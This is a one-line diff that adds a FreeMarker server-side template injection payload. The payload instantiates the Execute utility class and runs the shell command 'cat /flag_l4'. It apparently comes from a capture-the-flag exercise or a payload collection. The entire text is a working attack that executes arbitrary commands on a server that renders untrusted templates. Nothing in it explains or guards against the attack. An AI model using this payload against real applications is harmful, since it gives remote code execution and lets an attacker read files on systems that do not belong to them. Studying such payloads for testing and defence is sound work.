@@ -1,0 +1,1 @@
+<#assign ex="freemarker.template.utility.Execute"?new()>${ex("cat /flag_l4")}
